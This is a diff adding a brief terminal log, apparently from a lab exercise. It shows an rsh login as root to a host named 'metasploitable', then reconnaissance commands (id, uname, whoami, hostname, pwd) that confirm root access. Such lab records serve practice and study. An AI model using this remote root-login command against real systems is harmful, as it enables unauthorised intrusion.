@@ -1,0 +1,8 @@
+Script started on 2026-03-03 15:28:33-09:00 [COMMAND="rsh -l root 192.168.100.227 'id && uname -a && whoami && hostname && pwd'" <not executed on terminal>]
+uid=0(root) gid=0(root) groups=0(root)
+Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686 GNU/Linux
+root
+metasploitable
+/root
+
+Script done on 2026-03-03 15:28:33-09:00 [COMMAND_EXIT_CODE="0"]
